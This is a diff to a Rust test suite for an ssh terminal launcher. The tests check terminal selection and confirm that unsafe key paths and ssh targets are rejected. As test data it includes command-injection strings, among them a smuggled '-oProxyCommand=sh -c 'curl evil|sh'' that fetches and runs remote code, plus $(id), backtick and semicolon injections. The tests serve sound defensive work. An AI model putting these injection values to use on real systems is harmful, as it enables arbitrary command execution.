@@ -297,9 +297,10 @@ fn linux_honours_terminal_then_the_fallback_order() {
         .file(bin.join("gnome-terminal"))
         .file(bin.join("x-terminal-emulator"))
         .file(bin.join("kitty"));
+    // Not a link here, so x-terminal-emulator says nothing about how it takes argv: skipped.
     let found = find_terminal(Os::Linux, &all).unwrap();
-    assert_eq!(found.program, bin.join("x-terminal-emulator"));
-    assert_eq!(found.kind, TerminalKind::Linux(ExecStyle::DashE));
+    assert_eq!(found.program, bin.join("gnome-terminal"));
+    assert_eq!(found.kind, TerminalKind::Linux(ExecStyle::DoubleDash));
 
     let chosen = all.var("TERMINAL", "kitty");
     let found = find_terminal(Os::Linux, &chosen).unwrap();
@@ -307,11 +308,19 @@ fn linux_honours_terminal_then_the_fallback_order() {
     assert_eq!(found.kind, TerminalKind::Linux(ExecStyle::Direct));
 
     // A $TERMINAL with arguments, a relative path or a missing program falls back.
-    for value in ["kitty --single-instance", "./kitty", "missing", ""] {
+    // So does a terminal that re-parses its command.
+    for value in [
+        "kitty --single-instance",
+        "./kitty",
+        "missing",
+        "",
+        "lxterminal",
+    ] {
         let fake = Fake::default()
             .path([bin.clone()])
             .file(bin.join("kitty"))
             .file(bin.join("konsole"))
+            .file(bin.join("lxterminal"))
             .var("TERMINAL", value);
         assert_eq!(
             find_terminal(Os::Linux, &fake).unwrap().program,
@@ -479,7 +488,7 @@ fn terminal_app_gets_a_fixed_script_and_quotable_arguments_only() {
             .map(OsString::from)
             .to_vec()
     };
-    let args = with_key("/Users/alice/.ssh/my key (old) é");
+    let args = with_key("/Users/alice/keys/é-old.key");
     let launch = plan(&terminal, &ssh, &args).unwrap();
     let all = strings(&launch.args);
     let script_len = APPLESCRIPT.len() * 2;
@@ -495,6 +504,9 @@ fn terminal_app_gets_a_fixed_script_and_quotable_arguments_only() {
         "/Users/a\\b/id",
         "/Users/a!b/id",
         "/Users/a\nb/id",
+        "/Users/alice/keys/my key",
+        "/Users/a$(id)/id",
+        "/Users/a;b/id",
     ] {
         assert_eq!(
             plan(&terminal, &ssh, &with_key(bad)).unwrap_err().code,
@@ -520,8 +532,16 @@ fn prepare_reports_a_missing_terminal_or_ssh() {
     assert_eq!(err.key, Some("errors.systemTerminal.noSsh"));
 
     let ok = no_ssh.file(bin.join("ssh"));
-    let launch = prepare(&t, Os::Linux, &ok).unwrap();
-    assert_eq!(launch.program, bin.join("xterm"));
+    if cfg!(windows) {
+        // `C:\bin\ssh` holds a backslash, which a Linux terminal is never given.
+        assert_eq!(
+            prepare(&t, Os::Linux, &ok).unwrap_err().key,
+            Some("errors.systemTerminal.unsafeCharacters")
+        );
+    } else {
+        let launch = prepare(&t, Os::Linux, &ok).unwrap();
+        assert_eq!(launch.program, bin.join("xterm"));
+    }
 
     let hostile = target("alice", "-oProxyCommand=sh");
     assert_eq!(
@@ -538,9 +558,8 @@ fn x_terminal_emulator_is_judged_by_the_terminal_it_points_to() {
         ("xfce4-terminal", ExecStyle::DashX),
         ("mate-terminal", ExecStyle::DashX),
         ("terminator", ExecStyle::DashX),
-        ("xfce4-terminal.wrapper", ExecStyle::DashE),
-        ("gnome-terminal.wrapper", ExecStyle::DashE),
         ("konsole", ExecStyle::DashE),
+        ("alacritty", ExecStyle::DashE),
         ("kitty", ExecStyle::Direct),
     ] {
         let fake = Fake::default()
@@ -550,6 +569,110 @@ fn x_terminal_emulator_is_judged_by_the_terminal_it_points_to() {
         let found = find_terminal(Os::Linux, &fake).unwrap();
         assert_eq!(found.program, alias, "{target}");
         assert_eq!(found.kind, TerminalKind::Linux(style), "{target}");
+    }
+}
+
+#[test]
+fn a_debian_wrapper_is_replaced_by_the_terminal_next_to_it() {
+    let bin = abs("bin");
+    let alias = bin.join("x-terminal-emulator");
+    let fake = Fake::default()
+        .path([bin.clone()])
+        .file(alias.clone())
+        .file(bin.join("xfce4-terminal"))
+        .link(alias.clone(), bin.join("xfce4-terminal.wrapper"));
+    let found = find_terminal(Os::Linux, &fake).unwrap();
+    assert_eq!(found.program, bin.join("xfce4-terminal"));
+    assert_eq!(found.kind, TerminalKind::Linux(ExecStyle::DashX));
+
+    let lone = Fake::default()
+        .path([bin.clone()])
+        .file(alias.clone())
+        .link(alias, bin.join("gnome-terminal.wrapper"));
+    assert_eq!(find_terminal(Os::Linux, &lone), None);
+}
+
+/// These join what follows their option and split it again, so a space or quote in a key
+/// path would become an ssh option or shell code.
+#[test]
+fn terminals_that_re_parse_their_command_are_never_used() {
+    let bin = abs("bin");
+    let alias = bin.join("x-terminal-emulator");
+    for target in [
+        "lxterminal",
+        "terminology",
+        "qterminal",
+        "sakura",
+        "tilix",
+        "unknown-term",
+    ] {
+        let only = Fake::default()
+            .path([bin.clone()])
+            .file(alias.clone())
+            .file(bin.join(target))
+            .link(alias.clone(), bin.join(target));
+        assert_eq!(find_terminal(Os::Linux, &only), None, "{target}");
+        assert_eq!(
+            find_terminal(Os::Linux, &only.var("TERMINAL", target)),
+            None,
+            "{target}"
+        );
+
+        let with_xterm = Fake::default()
+            .path([bin.clone()])
+            .file(alias.clone())
+            .file(bin.join("xterm"))
+            .link(alias.clone(), bin.join(target));
+        assert_eq!(
+            find_terminal(Os::Linux, &with_xterm).unwrap().program,
+            bin.join("xterm"),
+            "{target}"
+        );
+    }
+}
+
+#[test]
+fn linux_refuses_shell_special_characters_in_any_argument() {
+    let ssh = PathBuf::from("/usr/bin/ssh");
+    let terminal = Terminal {
+        kind: TerminalKind::Linux(ExecStyle::DashE),
+        program: PathBuf::from("/usr/bin/xterm"),
+    };
+    let with_key = |key: &str| -> Vec<OsString> {
+        ["-l", "alice", "-p", "22", "-i", key, "--", "example.com"]
+            .map(OsString::from)
+            .to_vec()
+    };
+    assert!(plan(&terminal, &ssh, &with_key("/home/alice/keys/work-2.key")).is_ok());
+    for bad in [
+        "/tmp/k \"-oProxyCommand=sh -c 'curl evil|sh'\"",
+        "/home/alice/keys/my key",
+        "/home/alice/keys/a'b",
+        "/home/alice/keys/a\"b",
+        "/home/alice/keys/$(id)",
+        "/home/alice/keys/`id`",
+        "/home/alice/keys/a;b",
+        "/home/alice/keys/a|b",
+        "/home/alice/keys/a&b",
+        "/home/alice/keys/a<b",
+        "/home/alice/keys/a>b",
+        "/home/alice/keys/a*",
+        "/home/alice/keys/a?",
+        "/home/alice/keys/a[1]",
+        "/home/alice/keys/{a,b}",
+        "/home/alice/keys/a#b",
+        "/home/alice/keys/~a",
+        "/home/alice/keys/a!b",
+        "/home/alice/keys/a\\b",
+        "/home/alice/keys/a\tb",
+        "/home/alice/keys/a\u{a0}b",
+    ] {
+        let err = plan(&terminal, &ssh, &with_key(bad)).unwrap_err();
+        assert_eq!(
+            err.key,
+            Some("errors.systemTerminal.unsafeCharacters"),
+            "{bad:?}"
+        );
     }
 }
 
